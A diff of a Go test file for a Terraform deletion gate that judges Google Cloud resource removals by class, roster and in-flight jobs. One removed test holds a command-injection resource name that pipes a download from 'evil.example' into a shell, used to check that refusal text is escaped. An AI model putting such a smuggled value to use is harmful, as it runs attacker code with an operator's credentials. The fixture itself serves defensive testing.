@@ -2,6 +2,7 @@ package tf
 
 import (
 	"encoding/json"
+	"maps"
 	"os"
 	"slices"
 	"strings"
@@ -1714,89 +1715,257 @@ func destroyed(rc ResourceChange) ResourceChange {
 	return withInstance(rc)
 }
 
-// approving is the owner's delete list holding the entry that approves rc's
-// own removal — the address and the identity the plan shows there (ApprovalFor)
-// — which is what an approval is since Task 6.3. A test that means "the owner
-// approved this removal" writes this and not a bare address: the address alone
-// approves nothing any more, and a test written with one would pass over a rule
-// it no longer exercises.
-func approving(rc ResourceChange) []DeleteEntry { return []DeleteEntry{ApprovalFor(withInstance(rc))} }
+// inFlight is a job an installation has an execution in flight on, as a caller
+// that read Cloud Run hands it to the gate: the job's name and the service
+// account its executions run as (tf.InFlightJob, D3450).
+func inFlight(name, account string) []InFlightJob {
+	return []InFlightJob{{Name: name, Account: account}}
+}
 
-// TestManagedCoverAdmitsAListedDeleteOfAnAllowedResource: a delete of an exact
-// address on the owner's list whose resource the allowlist admits is admitted.
-// Every kept type, because every one of them is judged on the resource the
-// plan removes and each has its own rule.
-func TestManagedCoverAdmitsAListedDeleteOfAnAllowedResource(t *testing.T) {
-	for _, typ := range ManagedAllowedTypes() {
-		t.Run(typ, func(t *testing.T) {
-			rc := destroyed(managedKeptFixture[typ])
-			c := managedTestCover().WithDeleteEntries(approving(rc))
-			if out := c.NotCovered(managedPlan(rc), nil); len(out) != 0 {
-				t.Fatalf("a listed delete of the %s fixture is not covered: %q", typ, out)
+// gateAnswer is what BOTH halves of the managed gate answer about one removal:
+// the guard's two lists (tf.GuardManaged, as internal/managed reads them) and
+// the cover's two (D1545's split, as the same gate reads them). One removal and
+// one facts value, so the tests below read the gate rather than one half of it.
+type gateAnswer struct {
+	guardRefused, guardWarned []string
+	integrity, content        []string
+}
+
+func gateOn(rc ResourceChange, facts RemovalFacts) gateAnswer {
+	plan := managedPlan(rc)
+	refused, warned := GuardManaged(plan, facts, nil)
+	c := managedTestCover()
+	c.Facts = facts
+	integrity, content := c.NotCoveredSplit(plan, nil)
+	return gateAnswer{refused, warned, integrity, content}
+}
+
+// addressOf is the address a gate item is about: both halves write it first,
+// inside one Field, and the reason follows in a bracket.
+func addressOf(t *testing.T, item string) string {
+	t.Helper()
+	at := strings.Index(item, " (")
+	if at < 0 {
+		t.Fatalf("the item %q names no address", item)
+	}
+	return item[:at]
+}
+
+// refused is whether the gate refused this removal, and where the two halves
+// said so: the guard refuses with one item in its own shape, and the cover's
+// refusal lands in the integrity half (D1545 keeps a refusal a refusal). A
+// removal the gate admits is refused by neither.
+func (a gateAnswer) refused(t *testing.T, what string) (guard, cover string) {
+	t.Helper()
+	if len(a.guardWarned) != 0 {
+		t.Errorf("%s is warned about by the guard (%q), and rule 1 warns about no removal", what, a.guardWarned)
+	}
+	switch {
+	case len(a.guardRefused) == 0 && len(a.integrity) == 0:
+		return "", ""
+	case len(a.guardRefused) != 1 || len(a.integrity) != 1:
+		t.Fatalf("%s: the guard refuses %q and the cover's integrity half %q, and the two halves of the gate answer for one removal together", what, a.guardRefused, a.integrity)
+	}
+	if g, c := addressOf(t, a.guardRefused[0]), addressOf(t, a.integrity[0]); g != c {
+		t.Fatalf("%s: the guard refuses %s and the cover %s", what, g, c)
+	}
+	return a.guardRefused[0], a.integrity[0]
+}
+
+// TestGateAdmitsRegistryRemoval is DG1a's red step: a delete of an artifact
+// registry repository passes both halves of the gate with no entry of the
+// owner's delete list and no warning. The type is data-bearing under D1551 —
+// the images in it are what a delete destroys — and recreatable under D3430,
+// which supersedes it: Fugaro made the repository and the same apply makes it
+// again. While rule 1 read the type through D1551 the removal refused, and
+// while it read the list an unlisted one refused whatever its class.
+func TestGateAdmitsRegistryRemoval(t *testing.T) {
+	rc := destroyed(managedKeptFixture["google_artifact_registry_repository"])
+	if RemovalClass(rc, nil) != ClassRecreatable {
+		t.Fatalf("the %s fixture is %s, and this test is about a recreatable removal", rc.Type, RemovalClass(rc, nil))
+	}
+	a := gateOn(rc, RemovalFacts{})
+	if g, c := a.refused(t, "a delete of "+rc.Type); g != "" || c != "" {
+		t.Fatalf("a recreatable delete gives %q (guard) and %q (cover), want it admitted by both with no delete-list entry", g, c)
+	}
+}
+
+// TestGateRefusesSecretRemoval: a secret's removal is irreplaceable and both
+// halves refuse it in one sentence, which names no flag for its reader to pass.
+func TestGateRefusesSecretRemoval(t *testing.T) {
+	rc := destroyed(managedKeptFixture["google_secret_manager_secret"])
+	g, c := gateOn(rc, RemovalFacts{}).refused(t, "a delete of "+rc.Type)
+	if g == "" {
+		t.Fatalf("a delete of %s is admitted by the gate, want it refused: a secret's versions are not something an apply puts back", rc.Type)
+	}
+	for _, item := range []string{g, c} {
+		if !strings.Contains(item, irreplaceableRemovalReason) {
+			t.Errorf("the refusal is %q, want the class named (%s)", item, irreplaceableRemovalReason)
+		}
+		if strings.Contains(item, "--") || strings.Contains(item, "fugaro ") {
+			t.Errorf("the refusal %q names a flag or a command, and no flag admits a removal of this class (D3430)", item)
+		}
+	}
+}
+
+// TestGateRefusesPersonGrantRemoval: a grant to a person is membership, so its
+// removal is irreplaceable — `update` never deletes a member's grant on its own
+// — and the gate refuses it in one sentence. The roster D3454 fills is what
+// admits it: the same removal with that person's removal recorded passes both
+// halves, which is how a membership command that revoked what it could reach
+// lets the owning member's update remove the rest.
+func TestGateRefusesPersonGrantRemoval(t *testing.T) {
+	rc := destroyed(mrc("google_storage_bucket_iam_member", map[string]any{
+		"bucket": ManagedPrefix + "bucket", "member": "user:owner@example.com", "role": "roles/storage.objectViewer"}))
+	g, c := gateOn(rc, RemovalFacts{}).refused(t, "a delete of a grant to a person")
+	if g == "" || !strings.Contains(g, irreplaceableRemovalReason) || !strings.Contains(c, irreplaceableRemovalReason) {
+		t.Fatalf("a person's grant removal gives %q (guard) and %q (cover), want the class refused by both", g, c)
+	}
+	if out := gateOn(rc, RemovalFacts{People: []string{"user:owner@example.com"}}); len(out.guardRefused) != 0 || len(out.integrity) != 0 {
+		t.Fatalf("the same removal with the person's removal recorded gives %q (guard) and %q (cover), want it admitted: the roster is what admits a member's removal", out.guardRefused, out.integrity)
+	}
+}
+
+// TestGateDefersJobDeleteWithRunInFlight: a recreatable removal of a job, or of
+// the service account a job runs as, while an execution of that job is in
+// flight, is refused by both halves with one line saying it is left to a later
+// update — the shape whole-root retirement already gives the same fact (F38,
+// D3450), because deleting either takes the run with it.
+func TestGateDefersJobDeleteWithRunInFlight(t *testing.T) {
+	job := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
+	jobName, jobAccount := ManagedPrefix+"job", "fmgd-run"
+	g, c := gateOn(job, RemovalFacts{InFlight: inFlight(jobName, jobAccount)}).refused(t, "a job's delete while it runs")
+	if g == "" || !strings.Contains(g, "a later update removes it once that run has finished") || !strings.Contains(c, "a later update removes it once that run has finished") {
+		t.Fatalf("a job's delete with an execution in flight gives %q (guard) and %q (cover), want both to leave it to a later update", g, c)
+	}
+	// The account those executions run as: the same fact, named by the job.
+	sa := destroyed(managedKeptFixture["google_service_account"])
+	if account := str(sa.Change.Before["account_id"]); account != "fmgd-sa" {
+		t.Fatalf("the service account fixture's account_id is %q, and this test removes the account a job runs as", account)
+	}
+	g, c = gateOn(sa, RemovalFacts{InFlight: inFlight(jobName, "fmgd-sa")}).refused(t, "a service account's delete while a job runs as it")
+	if g == "" || !strings.Contains(g, jobName) || !strings.Contains(c, jobName) {
+		t.Fatalf("the delete of an account a job runs as gives %q (guard) and %q (cover), want both deferred and both naming the job", g, c)
+	}
+	// And a job no execution reaches is admitted: the deferral is a fact about
+	// this job, not about removals of jobs.
+	if out := gateOn(job, RemovalFacts{InFlight: inFlight("fmgd-other", "fmgd-other-sa")}); len(out.guardRefused) != 0 || len(out.integrity) != 0 {
+		t.Fatalf("a job's delete with another job's execution in flight gives %q (guard) and %q (cover), want it admitted", out.guardRefused, out.integrity)
+	}
+}
+
+// TestCoverAndGuardAgree: the two halves of the gate are one rule read twice,
+// so over every removal they must answer the same thing about the same address
+// — admitted by both, or refused by both with the same reason (D3427's rule is
+// why removalRefusal is one function; this is what holds it that way).
+func TestCoverAndGuardAgree(t *testing.T) {
+	person := destroyed(mrc("google_storage_bucket_iam_member", map[string]any{
+		"bucket": ManagedPrefix + "bucket", "member": "user:owner@example.com", "role": "roles/storage.objectViewer"}))
+	moved := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
+	moved.PreviousAddress = "module.managed.google_cloud_run_v2_job.was"
+	// The roster is the one fact a caller supplies; everything else the two
+	// halves read out of the plan and the facts below.
+	for name, tc := range map[string]struct {
+		rc    ResourceChange
+		facts RemovalFacts
+		why   string // what both halves must say, "" when both must admit
+	}{
+		"a recreatable job":             {destroyed(managedKeptFixture["google_cloud_run_v2_job"]), RemovalFacts{}, ""},
+		"a recreatable service account": {destroyed(managedKeptFixture["google_service_account"]), RemovalFacts{}, ""},
+		"a registry repository":         {destroyed(managedKeptFixture["google_artifact_registry_repository"]), RemovalFacts{}, ""},
+		"a secret":                      {destroyed(managedKeptFixture["google_secret_manager_secret"]), RemovalFacts{}, irreplaceableRemovalReason},
+		"a bucket":                      {destroyed(managedKeptFixture["google_storage_bucket"]), RemovalFacts{}, irreplaceableRemovalReason},
+		"a bucket object":               {destroyed(managedKeptFixture["google_storage_bucket_object"]), RemovalFacts{}, irreplaceableRemovalReason},
+		"an api key":                    {destroyed(managedKeptFixture["google_apikeys_key"]), RemovalFacts{}, irreplaceableRemovalReason},
+		"a person's grant":              {person, RemovalFacts{}, irreplaceableRemovalReason},
+		"a recorded person's grant":     {person, RemovalFacts{People: []string{"user:owner@example.com"}}, ""},
+		"an unclassified type":          {destroyed(mrc("google_compute_instance", map[string]any{"name": ManagedPrefix + "vm"})), RemovalFacts{}, irreplaceableRemovalReason},
+		"a job with an execution in flight": {destroyed(managedKeptFixture["google_cloud_run_v2_job"]),
+			RemovalFacts{InFlight: inFlight(ManagedPrefix+"job", "fmgd-run")}, "a later update removes it once that run has finished"},
+		"the account a job runs as": {destroyed(managedKeptFixture["google_service_account"]),
+			RemovalFacts{InFlight: inFlight(ManagedPrefix+"job", "fmgd-sa")}, "a later update removes it once that run has finished"},
+		"a removal moved here": {moved, RemovalFacts{}, "moved here from"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			g, c := gateOn(tc.rc, tc.facts).refused(t, name)
+			if tc.why == "" {
+				if g != "" || c != "" {
+					t.Fatalf("%s is refused (%q, %q), want both halves to admit it", name, g, c)
+				}
+				return
+			}
+			if !strings.Contains(g, tc.why) || !strings.Contains(c, tc.why) {
+				t.Fatalf("%s gives %q (guard) and %q (cover), want both to say %q", name, g, c, tc.why)
 			}
 		})
 	}
 }
 
-// TestManagedCoverRefusesAListedDeleteOfATypeOutsideTheAllowlist: the rule at
-// the cover, where the resource is judged. The address alone is not the
-// decision: a listed delete whose type the managed
-// list does not carry is refused, and the refusal names the type rule rather
-// than the actions, so a cover that admitted a listed delete unjudged would
-// fail here. The first two are dropped entries and the third is a type neither
-// list carries.
-func TestManagedCoverRefusesAListedDeleteOfATypeOutsideTheAllowlist(t *testing.T) {
-	for _, tc := range []struct{ typ, want string }{
-		// A type allowedTypes carries and the managed list dropped: the
-		// refusal names the decision that dropped it.
-		{"google_project_iam_member", "allowlist leaves out"},
-		{"google_monitoring_alert_policy", "allowlist leaves out"},
-		// A type neither list carries.
-		{"google_compute_instance", "a resource type outside the managed project's allowlist"},
-	} {
-		t.Run(tc.typ, func(t *testing.T) {
-			rc := destroyed(mrc(tc.typ, map[string]any{"name": ManagedPrefix + "x"}))
-			c := managedTestCover().WithDeleteEntries(approving(rc))
-			out := c.NotCovered(managedPlan(rc), nil)
-			if len(out) != 1 || !strings.HasPrefix(out[0], rc.Address+" (") {
-				t.Fatalf("a listed delete of %s gives %q, want one refusal at its own address", tc.typ, out)
+// TestManagedCoverJudgesAKeptTypesDeleteByItsClass: every type the allowlist
+// keeps, removed with nothing else about the plan: rule 1 admits the removal of
+// a recreatable one whatever else the plan does, and refuses an irreplaceable
+// one for the class, and the resource chain is read only for what it admitted —
+// so every kept type still has its own rule and this reads the two answers side
+// by side.
+func TestManagedCoverJudgesAKeptTypesDeleteByItsClass(t *testing.T) {
+	for _, typ := range ManagedAllowedTypes() {
+		t.Run(typ, func(t *testing.T) {
+			rc := destroyed(managedKeptFixture[typ])
+			out := managedTestCover().NotCovered(managedPlan(rc), nil)
+			if RemovalClass(rc, nil) == ClassRecreatable {
+				if len(out) != 0 {
+					t.Fatalf("a recreatable delete of the %s fixture gives %q, want it covered: the class alone decides it", typ, out)
+				}
+				return
 			}
-			if !strings.Contains(out[0], tc.want) {
-				t.Errorf("a listed delete of %s is refused for %q, want the type rule %q: the address alone is not the decision", tc.typ, out[0], tc.want)
-			}
-			if strings.Contains(out[0], "actions ") {
-				t.Errorf("a listed delete of %s is refused for its actions (%q), want the resource judged", tc.typ, out[0])
+			if len(out) != 1 || !strings.Contains(out[0], irreplaceableRemovalReason) {
+				t.Fatalf("an irreplaceable delete of the %s fixture gives %q, want the one class refusal", typ, out)
 			}
 		})
+	}
+}
+
+// TestManagedCoverWarnsAboutADeleteOfADroppedRecreatableType: a type the
+// managed allowlist drops and DG0's class calls recreatable — a monitoring
+// alert policy is one — is admitted by rule 1 and then recorded and warned
+// about by the type table (D1545), which is the one answer rule 1 leaves beside
+// its own for an admitted removal.
+func TestManagedCoverWarnsAboutADeleteOfADroppedRecreatableType(t *testing.T) {
+	rc := destroyed(mrc("google_monitoring_alert_policy", map[string]any{"display_name": ManagedPrefix + "x"}))
+	integrity, content := managedTestCover().NotCoveredSplit(managedPlan(rc), nil)
+	if len(integrity) != 0 {
+		t.Fatalf("a recreatable delete of a dropped type gives the integrity refusals %q, want none: the class admits it", integrity)
+	}
+	if len(content) != 1 || !strings.Contains(content[0], "allowlist leaves out") {
+		t.Fatalf("the same delete is warned about with %q, want the type table's own words", content)
 	}
 }
 
 // TestManagedCoverRefusesAnActionSetTerraformDoesNotWrite: managedActions'
 // sets are terraform's own, whole and in order, and a delete mixed with
-// another action is not one of them. The listed address does not make it a
-// replace: the set is refused for its actions rather than read as the delete
-// it resembles, so a set no terraform writes never reaches the resource rules.
+// another action is not one of them. The set is refused for its actions rather
+// than read as the delete it resembles, so a set no terraform writes never
+// reaches rule 1 or the resource rules.
 func TestManagedCoverRefusesAnActionSetTerraformDoesNotWrite(t *testing.T) {
 	for _, acts := range [][]string{{"delete", "update"}, {"update", "delete"}, {"create", "delete", "update"}} {
 		t.Run(strings.Join(acts, ","), func(t *testing.T) {
-			rc := managedKeptFixture["google_storage_bucket"]
+			rc := managedKeptFixture["google_cloud_run_v2_job"]
 			rc.Change.Actions = acts
-			c := managedTestCover().WithDeleteEntries(approving(rc))
-			out := c.NotCovered(managedPlan(rc), nil)
+			out := managedTestCover().NotCovered(managedPlan(rc), nil)
 			if len(out) != 1 || !strings.Contains(out[0], "actions "+strings.Join(acts, ", ")) {
-				t.Fatalf("the action set %v of a listed address gives %q, want the actions rule", acts, out)
+				t.Fatalf("the action set %v gives %q, want the actions rule", acts, out)
 			}
 		})
 	}
 }
 
 // TestManagedCoverAdmitsTheActionsThatRemoveNothing: read and no-op change or
-// read a resource without removing it, so neither asks for the owner's list and
-// neither reads a resource rule. read is the one of the four with no other
-// fixture in the tree — every read the real terraform outputs here is a data
-// source, refused by managedMode before the actions are read — so a
-// managed-mode read is pinned here for the action rule itself, beside the no-op
-// the other fixtures reach.
+// read a resource without removing it, so neither reaches rule 1 and neither
+// reads a resource rule. read is the one of the four with no other fixture in
+// the tree — every read the real terraform outputs here is a data source,
+// refused by managedMode before the actions are read — so a managed-mode read is
+// pinned here for the action rule itself, beside the no-op the other fixtures
+// reach.
 func TestManagedCoverAdmitsTheActionsThatRemoveNothing(t *testing.T) {
 	for _, acts := range [][]string{{"read"}, {"no-op"}} {
 		t.Run(strings.Join(acts, ","), func(t *testing.T) {
@@ -1812,293 +1981,116 @@ func TestManagedCoverAdmitsTheActionsThatRemoveNothing(t *testing.T) {
 // TestManagedCoverJudgesTheRemovedViewFromBefore: the removed view is the
 // resource the plan takes away, and nothing of the after is carried onto it —
 // a destroy's after_unknown describes a resource that will not exist, and an
-// import is about the resource a plan takes over rather than one it removes.
-// The listed destroy below is admitted on before alone, which is what removed
-// builds.
+// import is about the resource a plan takes over rather than one it removes. A
+// recreatable destroy below is admitted on before alone, which is what removed
+// builds; an import of a project this run's discovery never found, and a
+// retention lock, are read from the after and from the removed view and are
+// still refused.
 func TestManagedCoverJudgesTheRemovedViewFromBefore(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
-	rc.Change.AfterUnknown = map[string]any{"name": true,
-		"retention_policy": []any{map[string]any{"is_locked": true}}}
+	rc := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
+	rc.Change.AfterUnknown = map[string]any{"name": true, "template": []any{map[string]any{"labels": true}}}
 	rc.Change.Importing = &Importing{ID: "fugaro-tfstate-proj-1"}
-	c := managedTestCover().WithDeleteEntries(approving(rc))
-	if out := c.NotCovered(managedPlan(rc), nil); len(out) != 0 {
-		t.Fatalf("a listed destroy of a prefixed bucket gives %q, want it covered: the removed view is before and nothing of the after", out)
+	if out := managedTestCover().NotCovered(managedPlan(rc), nil); len(out) != 0 {
+		t.Fatalf("a destroy of a prefixed job gives %q, want it covered: the removed view is before and nothing of the after, and an import is about the resource a plan takes over", out)
 	}
 }
 
-// TestManagedCoverRefusesAListedDeleteOutsideTheManagedPrefix: the same for the
-// name rule — an allowed type whose removed resource is not the plan's own.
-func TestManagedCoverRefusesAListedDeleteOutsideTheManagedPrefix(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
-	rc.Change.Before = map[string]any{"name": "fugaro-runs-proj-1", "id": "fugaro-runs-proj-1"}
-	out := managedTestCover().WithDeleteEntries(approving(rc)).NotCovered(managedPlan(rc), nil)
-	if len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
-		t.Fatalf("a listed delete of a bucket outside the prefix gives %q, want the prefix rule", out)
-	}
-	// The same resource with the name it may carry: the fixture above fails on
-	// the name and on nothing else, and the entry is the owner's for the view
-	// the plan then shows.
-	rc.Change.Before = map[string]any{"name": ManagedPrefix + "bucket", "id": "fmgd-bucket"}
-	if out := managedTestCover().WithDeleteEntries(approving(rc)).NotCovered(managedPlan(rc), nil); len(out) != 0 {
-		t.Fatalf("the same delete with a prefixed name gives %q, want it covered", out)
-	}
-}
-
-// TestManagedCoverRefusesAListedDeleteOfAnAccountOutsideTheManagedProject: the
-// account rules are the resource judgement too — a listed delete of a grant on
-// the project's default compute account is refused.
-func TestManagedCoverRefusesAListedDeleteOfAnAccountOutsideTheManagedProject(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_service_account_iam_member"])
-	rc.Change.Before = map[string]any{
-		"id":                 "projects/proj-1/serviceAccounts/123456789-compute@developer.gserviceaccount.com/roles/iam.serviceAccountUser",
-		"service_account_id": "projects/proj-1/serviceAccounts/123456789-compute@developer.gserviceaccount.com",
-		"member":             "serviceAccount:" + managedAccount, "role": "roles/iam.serviceAccountUser"}
-	c := managedTestCover().WithDeleteEntries(approving(rc))
-	out := c.NotCovered(managedPlan(rc), nil)
-	if len(out) != 1 || !strings.Contains(out[0], "not a service account of the managed project") {
-		t.Fatalf("a listed delete of a grant on the default compute account gives %q, want the account rule", out)
-	}
-}
-
-// TestManagedCoverRefusesAListedDeleteOfALockedResource: the whole chain is
-// read on the removed view, the two lock rules included, so a resource whose
-// own state carries a locked retention is refused however its address is
-// listed — a decision NotCovered states, and the fail-closed direction: the
-// lock is not the plan's, and reading a shorter chain for a delete would be a
-// rule loosened rather than one read.
-func TestManagedCoverRefusesAListedDeleteOfALockedResource(t *testing.T) {
-	b := destroyed(managedKeptFixture["google_storage_bucket"])
-	b.Change.Before = map[string]any{"name": ManagedPrefix + "bucket",
-		"retention_policy": []any{map[string]any{"is_locked": true, "retention_period": "604800s"}}}
-	o := destroyed(managedKeptFixture["google_storage_bucket_object"])
-	o.Change.Before = map[string]any{"bucket": ManagedPrefix + "bucket", "name": "results.json",
-		"retention": []any{map[string]any{"mode": "Locked", "retain_until_time": "2030-01-01T00:00:00Z"}}}
-	for _, tc := range []struct {
-		rc   ResourceChange
-		want string // managedBucketLock's own words, and managedObjectLock's
-	}{
-		{b, "a bucket whose retention policy is locked"},
-		{o, "an object whose retention mode is Locked"},
-	} {
-		c := managedTestCover().WithDeleteEntries(approving(tc.rc))
-		out := c.NotCovered(managedPlan(tc.rc), nil)
-		if len(out) != 1 || !strings.Contains(out[0], tc.want) {
-			t.Fatalf("a listed delete of a locked %s gives %q, want %q", tc.rc.Type, out, tc.want)
-		}
-	}
-}
-
-// TestManagedCoverRefusalOfAShellCommandNameIsPasteable: the refusal an
-// unlisted removal draws prints the identity of the object the plan removes,
-// for its reader to copy into fugaro allow-delete — and the object's own name
-// is the plan's, not this program's. The name rule (managedName) does not
-// reach this one: for a bucket object the attribute managedNames names is the
-// BUCKET, so the object's own name is read out of the before view as it
-// stands. A plan carrying "fmgd-x;curl${IFS}evil.example|sh" there is a plan
-// whose refusal would otherwise hand its reader a command line to paste, with
-// the operator's credentials, so this pins the end the identity's escaping is
-// for: the sentence holds no byte a shell reads (tf.identityValue,
-// TestAnIdentityHoldsNoByteAShellWouldRead for the encoder itself).
-func TestManagedCoverRefusalOfAShellCommandNameIsPasteable(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket_object"])
-	rc.Change.Before = map[string]any{
-		"bucket": ManagedPrefix + "bucket", "name": `fmgd-x;curl${IFS}evil.example|sh`,
-		"id": ManagedPrefix + "bucket/x", "project": "proj-1", "generation": float64(1758000000000000)}
+// TestManagedCoverRefusesADeleteOutsideTheManagedPrefix: the same for the
+// name rule — an allowed, recreatable type whose removed resource is not the
+// plan's own.
+func TestManagedCoverRefusesADeleteOutsideTheManagedPrefix(t *testing.T) {
+	rc := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
+	rc.Change.Before["name"] = "fugaro-runs-proj-1"
 	out := managedTestCover().NotCovered(managedPlan(rc), nil)
-	if len(out) != 1 {
-		t.Fatalf("an unlisted delete of a bucket object gives %q, want one refusal", out)
+	if len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
+		t.Fatalf("a delete of a job outside the prefix gives %q, want the prefix rule", out)
 	}
-	// The identity the sentence prints, copied the way its reader copies it:
-	// what follows the sentence's own words, up to the bracket that closes its
-	// parenthetical. The sentence's own text is not part of it — it is this
-	// program's, and it holds an apostrophe of its own.
-	const mark = "(the plan removes "
-	i := strings.Index(out[0], mark)
-	if i < 0 {
-		t.Fatalf("the refusal does not name the object the plan removes:\n%s", out[0])
-	}
-	printed := strings.TrimSuffix(out[0][i+len(mark):], ")")
-	if strings.ContainsAny(printed, ";|&$`{}[]*?!~'\"") {
-		t.Errorf("the refusal prints the plan's own name raw, so a reader pasting it runs a command:\n%s", printed)
-	}
-	if !strings.Contains(printed, `fmgd-x\x3bcurl\x24\x7bIFS\x7devil.example\x7csh`) {
-		t.Errorf("the refusal does not carry the name as the identity escapes it:\n%s", printed)
+	// The same change with the name it may carry: the fixture above fails on
+	// the name and on nothing else, so the job's own account and template are
+	// what the rest of the chain reads.
+	rc.Change.Before["name"] = ManagedPrefix + "job"
+	if out := managedTestCover().NotCovered(managedPlan(rc), nil); len(out) != 0 {
+		t.Fatalf("the same delete with a prefixed name gives %q, want it covered", out)
 	}
 }
 
 // TestManagedCoverReplacesAreJudgedLikeDeletes: both of terraform's action
 // orders, and both halves — the resource the plan removes and the one it
-// creates. A replace of a listed address is refused when either half is not
-// one a managed plan may contain, and an unlisted one is refused whatever the
-// resources are.
+// creates. A replace of a recreatable type is refused when either half is not
+// one a managed plan may contain, and a replace of an irreplaceable one is
+// refused for its class whatever the two halves look like.
 func TestManagedCoverReplacesAreJudgedLikeDeletes(t *testing.T) {
 	for _, order := range [][]string{{"delete", "create"}, {"create", "delete"}} {
 		t.Run(strings.Join(order, ","), func(t *testing.T) {
 			replacing := func(before, after map[string]any) ResourceChange {
-				rc := managedKeptFixture["google_storage_bucket"]
+				rc := managedKeptFixture["google_cloud_run_v2_job"]
 				rc.Change.Actions = order
 				rc.Change.Before, rc.Change.After = before, after
 				return rc
 			}
-			prefixed, fugaro := map[string]any{"name": ManagedPrefix + "bucket"}, map[string]any{"name": "fugaro-tfstate-proj-1"}
-			// The owner's entry is for the object the change removes, which is
-			// the one in before (Task 6.3): each case below is handed the entry
-			// for its own removal, so what refuses it is the resource rule the
-			// case is about and never the list.
-			listed := func(rc ResourceChange) Deletable {
-				return managedTestCover().WithDeleteEntries(approving(rc))
+			prefixed := maps.Clone(managedKeptFixture["google_cloud_run_v2_job"].Change.After)
+			fugaro := maps.Clone(prefixed)
+			fugaro["name"] = "fugaro-tfstate-proj-1"
+			if out := managedTestCover().NotCovered(managedPlan(replacing(prefixed, prefixed)), nil); len(out) != 0 {
+				t.Fatalf("a replace of two allowed resources gives %q, want it covered", out)
 			}
-			if out := listed(replacing(prefixed, prefixed)).NotCovered(managedPlan(replacing(prefixed, prefixed)), nil); len(out) != 0 {
-				t.Fatalf("a listed replace of two allowed resources gives %q, want it covered", out)
+			if out := managedTestCover().NotCovered(managedPlan(replacing(fugaro, prefixed)), nil); len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
+				t.Fatalf("a replace whose removed resource is not the plan's gives %q, want the prefix rule", out)
 			}
-			if out := listed(replacing(fugaro, prefixed)).NotCovered(managedPlan(replacing(fugaro, prefixed)), nil); len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
-				t.Fatalf("a listed replace whose removed resource is not the plan's gives %q, want the prefix rule", out)
+			if out := managedTestCover().NotCovered(managedPlan(replacing(prefixed, fugaro)), nil); len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
+				t.Fatalf("a replace whose created resource is not the plan's gives %q, want the prefix rule", out)
 			}
-			if out := listed(replacing(prefixed, fugaro)).NotCovered(managedPlan(replacing(prefixed, fugaro)), nil); len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
-				t.Fatalf("a listed replace whose created resource is not the plan's gives %q, want the prefix rule", out)
-			}
-			// The unlisted replace, whose resources are both the plan's own:
-			// the list is the whole of the refusal, and the resource rules
-			// have nothing to say about it. The refusal prints the identity of
-			// the object the plan removes beside the address, because that is
-			// what an entry of the owner's list has to name and the address
-			// alone stopped being an entry (Task 6.3): an owner sent to record
-			// the address would write a list that approves nothing. The
-			// identity is read back from RemoveIdentityText, the rule's own
-			// answer, rather than spelled out here.
-			unlisted := managedPlan(replacing(prefixed, prefixed))
-			out := managedTestCover().NotCovered(unlisted, nil)
-			if len(out) != 1 || !strings.Contains(out[0], "not on the owner's delete list") {
-				t.Fatalf("an unlisted replace of two allowed resources gives %q, want the delete-list rule", out)
-			}
-			if id := RemoveIdentityText(unlisted.ResourceChanges[0]); !strings.Contains(out[0], id) {
-				t.Errorf("the refusal is %q, want the identity the owner's entry must carry named in it (%s)", out[0], id)
+			// An irreplaceable resource replaced: the class is the refusal, and
+			// it is read before either half of the change.
+			bucket := managedKeptFixture["google_storage_bucket"]
+			bucket.Change.Actions = order
+			bucket.Change.Before = maps.Clone(bucket.Change.After)
+			bucket.Change.After = maps.Clone(bucket.Change.Before)
+			out := managedTestCover().NotCovered(managedPlan(bucket), nil)
+			if len(out) != 1 || !strings.Contains(out[0], irreplaceableRemovalReason) {
+				t.Fatalf("a replace of %s gives %q, want the class refusal", bucket.Type, out)
 			}
 		})
 	}
 }
 
-// TestManagedCoverBindsAListedAddressToTheObjectItApproved: the entry of the
-// owner's list carries the identity of the object that was at the address when
-// the owner approved it (Task 6.3), and the cover admits a removal only when
-// the plan removes that object. A second delete at the same address — the
-// object re-created, so another id — is refused, which is the reuse the
-// address-only list allowed: the entry stands for one object, and the approval
-// it carries is spent when that object is gone.
-func TestManagedCoverBindsAListedAddressToTheObjectItApproved(t *testing.T) {
-	approved := destroyed(managedKeptFixture["google_storage_bucket"])
-	recreated := approved
-	recreated.Change.Before = map[string]any{"name": ManagedPrefix + "bucket", "id": "fmgd-bucket-2"}
-
-	if out := managedTestCover().WithDeleteEntries(approving(approved)).NotCovered(managedPlan(approved), nil); len(out) != 0 {
-		t.Fatalf("a delete of the object the entry names gives %q, want it covered", out)
-	}
-	out := managedTestCover().WithDeleteEntries(approving(approved)).NotCovered(managedPlan(recreated), nil)
-	if len(out) != 1 || !strings.Contains(out[0], "for another object") {
-		t.Fatalf("a listed address carrying another object gives %q, want it refused for the object", out)
-	}
-	if !strings.Contains(out[0], "fmgd-bucket-2") {
-		t.Errorf("the refusal is %q, want the object the plan removes named in it: it is what the owner re-approves", out[0])
-	}
-	// And the entry for the object the plan removes admits it: the rule
-	// refuses the reuse and not the delete.
-	if out := managedTestCover().WithDeleteEntries(approving(recreated)).NotCovered(managedPlan(recreated), nil); len(out) != 0 {
-		t.Fatalf("an entry bound to the object the plan removes gives %q, want it covered", out)
-	}
-	// A plan whose before view identifies nothing is refused whatever the list
-	// holds: there is nothing to match an entry against.
-	anonymous := approved
-	anonymous.Change.Before = map[string]any{"location": "us-east5"}
-	c := managedTestCover().WithDeleteEntries([]DeleteEntry{{Address: anonymous.Address, Before: "type=google_storage_bucket"}})
-	if out := c.NotCovered(managedPlan(anonymous), nil); len(out) != 1 || !strings.Contains(out[0], "does not identify") {
-		t.Fatalf("a removal the plan does not identify gives %q, want it refused for the missing identity", out)
-	}
-}
-
-// TestManagedCoverDeleteListIsExactAddresses: the list is compared as tf.Guard
-// compares it, by string equality. A listed x[0] admits nothing of x[1], and no
